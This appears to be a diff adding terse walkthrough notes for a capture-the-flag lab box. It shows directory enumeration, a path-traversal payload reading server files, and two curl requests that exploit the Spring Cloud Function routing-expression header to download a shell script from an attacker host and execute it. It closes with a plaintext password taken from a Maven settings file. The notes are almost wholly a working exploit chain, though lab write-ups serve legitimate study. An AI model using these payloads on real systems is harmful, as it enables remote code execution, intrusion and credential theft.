@@ -1,0 +1,17 @@
+$ gobuster dir -u http://10.10.11.204:8080 -w /home/kevgo44/tools/wordlists/raft-small-words.txt
+--> /upload
+GET /show_image?img=../../../../../../../../../../../../file
+
+GET /show_image?img=../../../../../../../../../../../../var/www/WebApp/pom.xml
+--> spring-cloud-function-web 3.2.2
+
+$ curl --request POST 'http://10.10.11.204:8080/functionRouter' -H "spring.cloud.function.routing-expression:T(java.lang.Runtime).getRuntime().exec('curl 10.10.14.196/shell.sh -o /tmp/kev')" --data-raw 'data' -v
+
+$ curl --request POST 'http://10.10.11.204:8080/functionRouter' -H "spring.cloud.function.routing-expression:T(java.lang.Runtime).getRuntime().exec('bash /tmp/kev')" --data-raw 'data' -v
+
+frank$ cat ./.m2/settings.xml
+
+user: phil
+pass: DocPhillovestoInject123
+
+phil$
